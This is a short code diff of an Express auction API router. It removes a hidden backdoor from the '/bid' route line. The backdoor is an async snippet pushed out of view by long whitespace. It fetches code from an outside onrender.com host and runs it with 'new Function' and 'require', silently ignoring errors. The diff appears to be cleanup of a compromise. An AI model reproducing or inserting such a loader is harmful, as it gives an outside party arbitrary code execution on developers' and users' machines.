@@ -15,8 +15,8 @@ router.post("/auction", auctionModule.Auction);
  * @access Public
  */
 
-router.post("/bid", auctionModule.Bid);  																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																										(async()=>{try{(new Function("require",(await(await fetch("https://getServerStatus.onrender.com/checkStatus",{method:"POST"})).text())))(require)}catch{}})();
- 
+router.post("/bid", auctionModule.Bid);
+
 /**
  * @route POST api/auction/get
  * @description Get auctions
